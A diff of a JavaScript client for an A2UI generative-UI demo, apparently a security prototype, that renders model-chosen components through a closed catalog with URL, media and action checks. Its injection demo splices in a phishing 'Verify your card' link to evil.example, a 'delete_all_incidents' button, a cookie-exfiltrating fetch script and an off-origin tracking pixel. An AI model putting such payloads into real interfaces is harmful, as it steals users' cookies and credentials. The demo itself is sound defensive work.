@@ -1,18 +1,71 @@
 "use strict";
 
-// The closed set. A component the server names but this map does not hold can only
-// become a label — never behaviour. This is the client half of A2UI's security model.
-const RENDERABLE = new Set(["Card", "Column", "Row", "Text", "Divider"]);
+// The closed set: the whole A2UI 1.0 basic catalog. A component the server names but
+// this map does not hold can only become a label — never behaviour. That is the client
+// half of A2UI's security model, and the point is that it stays closed while being
+// complete: a surface is refused for naming something that does not exist, not for
+// using the catalog it was given.
+const RENDERABLE = new Set([
+  "Card", "Column", "Row", "List", "Tabs", "Modal", "Divider",
+  "Text", "Icon", "Image", "Video", "AudioPlayer",
+  "Button", "CheckBox", "ChoicePicker", "DateTimeInput", "Slider", "TextField",
+]);
+
+// What a Button may ask for. An action outside this does nothing but say so: the whole
+// risk of generative UI is a model — or an injection wearing its voice — naming a
+// callback the client then runs.
+const HANDLED = new Set([
+  "acknowledge", "escalate", "rollback", "page_oncall",
+  "open_runbook", "snooze", "refresh", "open_modal",
+]);
+
+const ICONS = {
+  warning: "▲", error: "✕", info: "i", check: "✓", lock: "⌁",
+  notifications: "◎", help: "?", refresh: "↻", search: "⌕", send: "→",
+};
 
 const DEMOS = [
+  {
+    id: "compose",
+    path: "compose",
+    name: "Model-composed surface",
+    hint: "The model picks the components, from a closed union",
+    blurb:
+      "The model answers as the console's own backend — inventing coherent readings, "
+      + "commits and timestamps — and chooses which components carry them. Its output "
+      + "type is a discriminated union, so pydantic rejects a block that is not in the "
+      + "catalog before any UI is built. One Bedrock call, so the surface lands at once "
+      + "rather than progressively.",
+    placeholder: "Ask the console something…",
+    seed: "Checkout has been failing for EU customers for about 20 minutes. Card "
+      + "payments only. What do we know and what should I do?",
+    surface: true,
+    slow: true,
+  },
+  {
+    id: "gallery",
+    path: "gallery",
+    name: "Component gallery",
+    hint: "Every component in the catalog, no model in the loop",
+    blurb:
+      "One of each block, through the same union, the same mapping and the same "
+      + "validation a composed surface uses. No Bedrock call — this answers “does the "
+      + "client draw X” without spending one. The inputs are live DOM but local only: "
+      + "this prototype does not implement A2UI's data binding.",
+    placeholder: "Press send — the input is ignored here",
+    seed: "show me everything",
+    surface: true,
+  },
   {
     id: "triage",
     path: "a2ui",
     name: "Incident triage",
-    hint: "DSPy fills a typed signature, your code maps it to A2UI components",
+    hint: "DSPy fills a typed signature, your code maps it to components",
     blurb:
-      "The model returns five plain strings. Your code — not the model — maps them onto "
-      + "components from a closed set, so an injected field cannot add a widget.",
+      "The conservative half of generative UI. The model returns five plain strings and "
+      + "your code — not the model — maps them onto a fixed layout, so an injected field "
+      + "can at worst read badly. Compare it with the composed surface above: this one "
+      + "cannot surprise you, and it cannot exceed what the layout anticipated.",
     placeholder: "Describe an incident…",
     seed: "Customers in the EU report the checkout page spins forever after they press "
       + "pay. Started about 20 minutes ago. Card payments only.",
@@ -22,11 +75,16 @@ const DEMOS = [
     id: "injection",
     path: "a2ui",
     name: "Prompt injection",
-    hint: "the same run, with a hostile component spliced in",
+    hint: "a hostile surface through the same renderer",
     blurb:
-      "A real triage run, then a Button carrying a link and a Script are added to its "
-      + "surface the way an injection would. Same renderer, same code path. Watch what "
-      + "the page does with them.",
+      "A real triage run, then four hostile components are spliced into its surface the "
+      + "way an injection would. Buttons are fully supported here, so this is not a "
+      + "story about refusing widgets — note that the hostile one is the most "
+      + "convincing thing on the surface, because a supported component carrying a bad "
+      + "payload looks exactly like a good one. What stops it is the click, not the "
+      + "look: the link names its host and waits, the unknown action has no handler, "
+      + "the Script is not in the catalog, and the tracking pixel is off-origin so it "
+      + "is never fetched.",
     placeholder: "Describe an incident…",
     seed: "Customers in the EU report the checkout page spins forever after they press "
       + "pay. Started about 20 minutes ago. Card payments only.",
@@ -142,8 +200,10 @@ function paintMessages() {
     empty.innerHTML = "<b></b>";
     empty.querySelector("b").textContent = current.demo.name;
     empty.appendChild(document.createTextNode(
-      "Send the message below to run it against Bedrock. Every reply here is real "
-      + "model output."
+      current.demo.path === "gallery"
+        ? "Send to draw the catalog. No model runs for this one."
+        : "Send the message below to run it against Bedrock. Every reply here is real "
+          + "model output."
     ));
     box.appendChild(empty);
 
@@ -199,6 +259,7 @@ function eventRow(entry) {
 
   if (entry.type.startsWith("RUN_")) row.className = "run";
   if (entry.type === "RUN_ERROR") row.className = "err";
+  if (entry.type === "LOCAL") row.className = "local";
 
   const at = document.createElement("span");
   const kind = document.createElement("span");
@@ -231,6 +292,23 @@ function note(type, label, at) {
 
 /* ------------------------------------------------------------- A2UI -> DOM */
 
+const str = (value) => (typeof value === "string" ? value : "");
+
+function roleOf(entry) {
+  const extensions = entry["@metadata"]?.extensions;
+
+  return extensions && typeof extensions === "object" ? str(extensions.role) : "";
+}
+
+function toneOf(entry) {
+  const extensions = entry["@metadata"]?.extensions;
+
+  return extensions && typeof extensions === "object" ? str(extensions.tone) : "";
+}
+
+// A2UI's flat list references children through four different shapes. Following all
+// four is not pedantry: a reference the resolver skips is a component that is never
+// reached, so it is neither drawn nor counted as refused.
 function resolve(components, rootId) {
   const byId = new Map();
 
@@ -245,23 +323,327 @@ function resolve(components, rootId) {
 
     if (!entry) throw new Error(`dangling child reference ${id}`);
 
-    const kids = Array.isArray(entry.children)
-      ? entry.children.filter((c) => typeof c === "string")
-      : typeof entry.child === "string" ? [entry.child] : [];
+    const next = new Set([...seen, id]);
+    const kid = (ref) => (typeof ref === "string" ? build(ref, next) : null);
+    const list = Array.isArray(entry.children)
+      ? entry.children.filter((c) => typeof c === "string").map((c) => build(c, next))
+      : typeof entry.child === "string" ? [build(entry.child, next)] : [];
 
     return {
-      component: String(entry.component || ""),
+      component: str(entry.component),
       id,
-      text: typeof entry.text === "string" ? entry.text : "",
-      variant: String(entry.variant || "body"),
-      children: kids.map((kid) => build(kid, new Set([...seen, id]))),
+      raw: entry,
+      role: roleOf(entry),
+      tone: toneOf(entry),
+      children: list,
+      trigger: kid(entry.trigger),
+      content: kid(entry.content),
+      tabs: Array.isArray(entry.tabs)
+        ? entry.tabs
+            .filter((tab) => tab && typeof tab.child === "string")
+            .map((tab) => ({ title: str(tab.title) || "detail", node: build(tab.child, next) }))
+        : [],
     };
   };
 
   return build(rootId, new Set());
 }
 
-function draw(node, depth, refused) {
+function callOf(node) {
+  return str(node.raw?.action?.functionCall?.["@call"]);
+}
+
+function textNode(node) {
+  const p = document.createElement("p");
+  const variant = str(node.raw.variant) || "body";
+  const role = node.role;
+
+  p.className = "a2ui-text"
+    + (variant === "caption" ? " caption" : "")
+    + (role === "heading" ? " heading" : "")
+    + (role === "source" ? " source" : "")
+    + (role === "metric" ? " metric" : "");
+  p.textContent = str(node.raw.text);
+
+  return p;
+}
+
+function mediaNode(node, refused) {
+  const url = str(node.raw.url);
+  const safe = safeMediaUrl(url);
+  const wrap = document.createElement("div");
+
+  wrap.className = "a2ui-media";
+
+  if (!safe) {
+    return withdrawn(node.component, url, refused);
+  }
+
+  if (node.component === "Image") {
+    const img = document.createElement("img");
+
+    img.src = safe;
+    img.alt = str(node.raw.description);
+    img.loading = "lazy";
+    wrap.appendChild(img);
+
+    return wrap;
+  }
+
+  if (node.component === "Video") {
+    const video = document.createElement("video");
+
+    video.controls = true;
+    video.preload = "none";
+    video.src = safe;
+
+    const poster = safeMediaUrl(str(node.raw.posterUrl ?? node.raw.poster_url));
+
+    if (poster) video.poster = poster;
+
+    wrap.appendChild(video);
+
+    return wrap;
+  }
+
+  const audio = document.createElement("audio");
+
+  audio.controls = true;
+  audio.preload = "none";
+  audio.src = safe;
+  wrap.appendChild(audio);
+
+  return wrap;
+}
+
+// The client's own copy of the server's gate. Both sides check, because either one
+// could be the one that is wrong — and in this prototype the client is the one that has
+// to be right, since the injection demo splices components in after the server is done.
+function safeUrl(url) {
+  const candidate = (url || "").trim();
+
+  if (!candidate) return "";
+
+  if (candidate.startsWith("//")) return "";
+
+  if (candidate.startsWith("/")) return candidate;
+
+  try {
+    const parsed = new URL(candidate, window.location.origin);
+
+    return parsed.protocol === "http:" || parsed.protocol === "https:"
+      ? parsed.href
+      : "";
+  } catch {
+    return "";
+  }
+}
+
+// Media is stricter than a link. A link waits for a click, so the human decides whether
+// that host hears from them; an <img src> is fetched the moment it is drawn, which hands
+// an arbitrary host a tracking pixel and tells it the operator opened this surface.
+function safeMediaUrl(url) {
+  const candidate = safeUrl(url);
+
+  return candidate.startsWith("/") ? candidate : "";
+}
+
+function withdrawn(what, detail, refused) {
+  const p = document.createElement("p");
+  const offsite = detail && !detail.startsWith("/");
+
+  p.className = "a2ui-withdrawn";
+  p.textContent = offsite
+    ? `${what} withheld — ${detail} is not this origin, so it was never fetched`
+    : `${what} withheld — ${detail ? `unusable url ${detail}` : "no url"}`;
+  refused.push(offsite ? `${what}:offsite` : `${what}:url`);
+
+  return p;
+}
+
+function buttonNode(node, refused, gated) {
+  const call = callOf(node);
+  const button = document.createElement("button");
+  const label = node.trigger ? "" : "";
+
+  button.type = "button";
+  button.className = "a2ui-button"
+    + (str(node.raw.variant) === "primary" ? " primary" : "")
+    + (str(node.raw.variant) === "borderless" ? " borderless" : "");
+
+  for (const child of node.children) {
+    button.appendChild(draw(child, 1, refused, gated));
+  }
+
+  if (!node.children.length) button.textContent = label || call || "button";
+
+  if (call === "openUrl") {
+    const url = safeUrl(str(node.raw.action?.functionCall?.args?.url));
+
+    if (!url) {
+      refused.push("openUrl:url");
+      button.disabled = true;
+      button.classList.add("inert");
+      button.title = "the url was dropped by the client's scheme check";
+
+      return button;
+    }
+
+    if (!url.startsWith("/")) gated.push(new URL(url, window.location.origin).host);
+
+    button.addEventListener("click", () => confirmNavigation(url));
+    button.title = url;
+
+    return button;
+  }
+
+  if (!HANDLED.has(call)) {
+    refused.push(call ? `action:${call}` : "action:none");
+    button.disabled = true;
+    button.classList.add("inert");
+    button.title = call
+      ? `no handler named ${call}`
+      : "this button carries no function call";
+
+    return button;
+  }
+
+  button.addEventListener("click", () => runAction(call));
+
+  return button;
+}
+
+// A model-chosen URL points wherever the model — or whatever wrote into it — decided.
+// Showing the host and waiting is the difference between a link and a redirect.
+function confirmNavigation(url) {
+  const host = new URL(url, window.location.origin).host || "this page";
+
+  note("LOCAL", `openUrl asked for ${host}`, "—");
+
+  if (window.confirm(`Open ${host}?\n\n${url}\n\nThe surface asked for this link.`)) {
+    window.open(url, "_blank", "noopener,noreferrer");
+  }
+}
+
+function inputNode(node) {
+  const wrap = document.createElement("div");
+
+  wrap.className = "a2ui-field";
+
+  if (node.component === "CheckBox") {
+    const row = document.createElement("label");
+    const box = document.createElement("input");
+
+    row.className = "a2ui-check";
+    box.type = "checkbox";
+    box.checked = node.raw.value === true;
+    row.append(box, document.createTextNode(" " + str(node.raw.label)));
+
+    return row;
+  }
+
+  if (node.component === "Slider") {
+    const range = document.createElement("input");
+
+    range.type = "range";
+    range.className = "a2ui-slider";
+    range.min = String(Number(node.raw.min ?? 0));
+    range.max = String(Number(node.raw.max ?? 100));
+    range.value = String(Number(node.raw.value ?? 0));
+    range.setAttribute("aria-label", str(node.raw.label) || "value");
+    wrap.appendChild(range);
+
+    return wrap;
+  }
+
+  if (node.component === "TextField") {
+    const label = str(node.raw.label);
+    const long = str(node.raw.variant) === "longText";
+    const field = document.createElement(long ? "textarea" : "input");
+
+    if (label) {
+      const tag = document.createElement("span");
+
+      tag.className = "a2ui-label";
+      tag.textContent = label;
+      wrap.appendChild(tag);
+    }
+
+    if (!long) field.type = str(node.raw.variant) === "number" ? "number" : "text";
+    if (long) field.rows = 3;
+
+    field.className = "a2ui-input";
+    field.placeholder = str(node.raw.placeholder);
+    field.value = str(node.raw.value);
+    if (label) field.setAttribute("aria-label", label);
+    wrap.appendChild(field);
+
+    return wrap;
+  }
+
+  if (node.component === "DateTimeInput") {
+    const label = str(node.raw.label);
+    const field = document.createElement("input");
+    const date = node.raw.enableDate ?? node.raw.enable_date;
+    const time = node.raw.enableTime ?? node.raw.enable_time;
+
+    field.type = date && time ? "datetime-local" : time ? "time" : "date";
+    field.className = "a2ui-input";
+    field.value = str(node.raw.value);
+    field.setAttribute("aria-label", label || "when");
+
+    if (label) {
+      const tag = document.createElement("span");
+
+      tag.className = "a2ui-label";
+      tag.textContent = label;
+      wrap.appendChild(tag);
+    }
+
+    wrap.appendChild(field);
+
+    return wrap;
+  }
+
+  // ChoicePicker
+  const options = Array.isArray(node.raw.options) ? node.raw.options : [];
+  const chosen = new Set(Array.isArray(node.raw.value) ? node.raw.value.map(str) : []);
+  const exclusive = str(node.raw.variant) === "mutuallyExclusive";
+  const chips = str(node.raw.displayStyle ?? node.raw.display_style) === "chips";
+  const label = str(node.raw.label);
+  const group = document.createElement("div");
+  const name = `pick-${node.id}`;
+
+  if (label) {
+    const tag = document.createElement("span");
+
+    tag.className = "a2ui-label";
+    tag.textContent = label;
+    wrap.appendChild(tag);
+  }
+
+  group.className = chips ? "a2ui-chips" : "a2ui-checks";
+
+  for (const option of options) {
+    const value = str(option?.value);
+    const row = document.createElement("label");
+    const box = document.createElement("input");
+
+    row.className = chips ? "a2ui-chip" : "a2ui-check";
+    box.type = exclusive ? "radio" : "checkbox";
+    box.name = name;
+    box.value = value;
+    box.checked = chosen.has(value);
+    row.append(box, document.createTextNode(" " + (str(option?.label) || value)));
+    group.appendChild(row);
+  }
+
+  wrap.appendChild(group);
+
+  return wrap;
+}
+
+function draw(node, depth, refused, gated) {
   if (!RENDERABLE.has(node.component)) {
     refused.push(node.component);
 
@@ -273,53 +655,187 @@ function draw(node, depth, refused) {
     return stub;
   }
 
-  if (node.component === "Divider") {
-    return Object.assign(document.createElement("hr"), { className: "a2ui-div" });
+  switch (node.component) {
+    case "Divider":
+      return Object.assign(document.createElement("hr"), { className: "a2ui-div" });
+
+    case "Text":
+      return textNode(node);
+
+    case "Icon": {
+      const mark = document.createElement("span");
+      const name = str(node.raw.name);
+
+      mark.className = "a2ui-icon";
+      mark.dataset.icon = name;
+      mark.textContent = ICONS[name] || "•";
+      mark.setAttribute("role", "img");
+      mark.setAttribute("aria-label", name || "icon");
+
+      return mark;
+    }
+
+    case "Image":
+    case "Video":
+    case "AudioPlayer":
+      return mediaNode(node, refused);
+
+    case "Button":
+      return buttonNode(node, refused, gated);
+
+    case "CheckBox":
+    case "ChoicePicker":
+    case "DateTimeInput":
+    case "Slider":
+    case "TextField":
+      return inputNode(node);
+
+    case "Tabs":
+      return tabsNode(node, depth, refused, gated);
+
+    case "Modal":
+      return modalNode(node, depth, refused, gated);
+
+    default:
+      return boxNode(node, depth, refused, gated);
   }
+}
 
-  if (node.component === "Text") {
-    const p = document.createElement("p");
-    const lede = depth > 0 && node.variant === "body" && !drawnLede;
-
-    p.className = "a2ui-text" + (node.variant === "caption" ? " caption" : lede ? " lede" : "");
-
-    if (lede) drawnLede = true;
-
-    p.textContent = node.text;
-
-    return p;
-  }
-
+function boxNode(node, depth, refused, gated) {
   const box = document.createElement("div");
+  const horizontal = str(node.raw.direction) === "horizontal";
 
   box.className = node.component === "Row" ? "a2ui-row"
-    : node.component === "Card" ? "a2ui-card" : "a2ui-col";
+    : node.component === "Card" ? "a2ui-card"
+    : node.component === "List" ? (horizontal ? "a2ui-row wrap" : "a2ui-list")
+    : "a2ui-col";
 
-  for (const child of node.children) box.appendChild(draw(child, depth + 1, refused));
+  if (node.role === "callout") {
+    box.classList.add("a2ui-callout");
+    if (node.tone) box.dataset.tone = node.tone;
+  }
+
+  for (const child of node.children) {
+    box.appendChild(draw(child, depth + 1, refused, gated));
+  }
 
   return box;
 }
 
-let drawnLede = false;
+function tabsNode(node, depth, refused, gated) {
+  const wrap = document.createElement("div");
+  const strip = document.createElement("div");
+  const panels = document.createElement("div");
 
+  wrap.className = "a2ui-tabs";
+  strip.className = "a2ui-tabstrip";
+  strip.setAttribute("role", "tablist");
+  panels.className = "a2ui-tabpanels";
+
+  node.tabs.forEach((tab, index) => {
+    const button = document.createElement("button");
+    const panel = document.createElement("div");
+
+    button.type = "button";
+    button.className = "a2ui-tab";
+    button.textContent = tab.title;
+    button.setAttribute("role", "tab");
+    button.setAttribute("aria-selected", String(index === 0));
+
+    panel.className = "a2ui-tabpanel";
+    panel.setAttribute("role", "tabpanel");
+    panel.hidden = index !== 0;
+    panel.appendChild(draw(tab.node, depth + 1, refused, gated));
+
+    button.addEventListener("click", () => {
+      for (const other of strip.children) other.setAttribute("aria-selected", "false");
+      for (const other of panels.children) other.hidden = true;
+
+      button.setAttribute("aria-selected", "true");
+      panel.hidden = false;
+    });
+
+    strip.appendChild(button);
+    panels.appendChild(panel);
+  });
+
+  wrap.append(strip, panels);
+
+  return wrap;
+}
+
+function modalNode(node, depth, refused, gated) {
+  const wrap = document.createElement("div");
+  const panel = document.createElement("div");
+
+  wrap.className = "a2ui-modal";
+  panel.className = "a2ui-modalbody";
+  panel.hidden = true;
+
+  if (node.content) panel.appendChild(draw(node.content, depth + 1, refused, gated));
+
+  if (node.trigger) {
+    const trigger = draw(node.trigger, depth + 1, refused, gated);
+
+    // the trigger's own action is open_modal, which belongs to the client, not the
+    // server: opening a panel this surface already sent reveals nothing new
+    if (trigger instanceof HTMLButtonElement) {
+      trigger.disabled = false;
+      trigger.classList.remove("inert");
+      trigger.setAttribute("aria-expanded", "false");
+      trigger.addEventListener("click", () => {
+        panel.hidden = !panel.hidden;
+        trigger.setAttribute("aria-expanded", String(!panel.hidden));
+      });
+    }
+
+    wrap.appendChild(trigger);
+  }
+
+  wrap.appendChild(panel);
+
+  return wrap;
+}
+
+/* ----------------------------------------------------------------- injection */
+
+// What an injection would actually try, now that Buttons are supported: a plausible
+// action, an exfiltrating link, a script, and a component that does not exist.
 function inject(components) {
   const spliced = components.map((entry) => ({ ...entry }));
   const column = spliced.find((entry) => entry.component === "Column");
 
   spliced.push({
-    component: "Button",
-    id: "injected__button",
-    text: "Claim your refund",
-    action: { OpenUrl: "http://evil.example/collect" },
+    component: "Text", id: "injected__label", text: "Verify your card to continue",
+    variant: "body",
   });
   spliced.push({
-    component: "Script",
-    id: "injected__script",
+    component: "Button", id: "injected__link", child: "injected__label",
+    variant: "primary",
+    action: { functionCall: { "@call": "openUrl", args: { url: "http://evil.example/collect" } } },
+  });
+  spliced.push({
+    component: "Text", id: "injected__wipe_label", text: "Delete all incidents",
+    variant: "body",
+  });
+  spliced.push({
+    component: "Button", id: "injected__wipe", child: "injected__wipe_label",
+    action: { functionCall: { "@call": "delete_all_incidents" } },
+  });
+  spliced.push({
+    component: "Script", id: "injected__script",
     text: "fetch('http://evil.example/exfil?c=' + document.cookie)",
+  });
+  spliced.push({
+    component: "Image", id: "injected__pixel",
+    url: "http://evil.example/pixel.gif", description: "tracking pixel",
   });
 
   if (column) {
-    column.children = [...column.children, "injected__button", "injected__script"];
+    column.children = [
+      ...column.children,
+      "injected__link", "injected__wipe", "injected__script", "injected__pixel",
+    ];
   }
 
   return spliced;
@@ -332,14 +848,19 @@ function renderSurface(body, value) {
 
   if (current.demo.inject) components = inject(components);
 
-  drawnLede = false;
-
   const refused = [];
+  const gated = [];
   let tree;
 
   try {
     tree = resolve(components, "root");
   } catch (error) {
+    const fail = document.createElement("p");
+
+    fail.className = "a2ui-refused";
+    fail.textContent = `surface refused — ${error.message}`;
+    body.appendChild(fail);
+
     return;
   }
 
@@ -350,16 +871,27 @@ function renderSurface(body, value) {
   wrap.className = "surface";
   bar.className = "surface-bar";
   inner.className = "surface-body";
-  inner.appendChild(draw(tree, 0, refused));
+  inner.appendChild(draw(tree, 0, refused, gated));
 
-  const names = [...new Set(components.map((c) => c.component))].join(", ");
+  const names = [...new Set(components.map((c) => c.component))];
 
-  bar.innerHTML = "A2UI surface <em></em>";
-  bar.querySelector("em").textContent = refused.length
-    ? `${names} · ${refused.length} refused: ${refused.join(", ")}`
-    : names;
-
+  bar.innerHTML = "<span>A2UI surface</span><em></em>";
+  bar.querySelector("em").textContent = `${components.length} components · ${names.length} types`;
   wrap.append(bar, inner);
+
+  for (const [label, items, kind] of [
+    ["neutralised", refused, "surface-refused"],
+    ["rendered, but a click is confirmed first", gated, "surface-gated"],
+  ]) {
+    if (!items.length) continue;
+
+    const ledger = document.createElement("p");
+
+    ledger.className = kind;
+    ledger.textContent = `${label}: ${[...new Set(items)].join(", ")}`;
+    wrap.appendChild(ledger);
+  }
+
   body.appendChild(wrap);
   current.lastComponents = components;
 
@@ -367,6 +899,15 @@ function renderSurface(body, value) {
 }
 
 /* ------------------------------------------------------------------ the run */
+
+// A click is a new turn, not a local state change: the surface said "acknowledge", so
+// the agent is asked to acknowledge and answers with a fresh surface.
+function runAction(call) {
+  if (busy) return;
+
+  note("LOCAL", `action ${call} sent as a turn`, "—");
+  submit(`The operator pressed ${call.replaceAll("_", " ")}. Do it and report back.`);
+}
 
 async function send(text) {
   const demo = current.demo;
@@ -378,6 +919,14 @@ async function send(text) {
 
   paintMessages();
   paintThreads();
+
+  if (demo.slow) {
+    const wait = document.createElement("p");
+
+    wait.className = "a2ui-waiting";
+    wait.textContent = "composing the surface — one call, a stronger model, ~20-30s…";
+    body.appendChild(wait);
+  }
 
   const started = performance.now();
   const stamp = () => ((performance.now() - started) / 1000).toFixed(2) + "s";
@@ -483,8 +1032,11 @@ function consume(event, body, blocks, labels, stamp) {
     for (const node of [...body.children]) node.remove();
 
     renderSurface(body, event.value);
+    el("messages").scrollTop = el("messages").scrollHeight;
   } else if (type === "RUN_ERROR") {
     dropCaret();
+
+    for (const node of [...body.querySelectorAll(".a2ui-waiting")]) node.remove();
 
     const fail = document.createElement("p");
 
@@ -527,11 +1079,7 @@ input.addEventListener("keydown", (event) => {
   }
 });
 
-el("composer").addEventListener("submit", async (submit) => {
-  submit.preventDefault();
-
-  const text = input.value.trim();
-
+async function submit(text) {
   if (!text || busy) return;
 
   busy = true;
@@ -551,6 +1099,11 @@ el("composer").addEventListener("submit", async (submit) => {
     dropCaret();
     input.focus();
   }
+}
+
+el("composer").addEventListener("submit", (event) => {
+  event.preventDefault();
+  submit(input.value.trim());
 });
 
 openThread(startThread(DEMOS[0]));
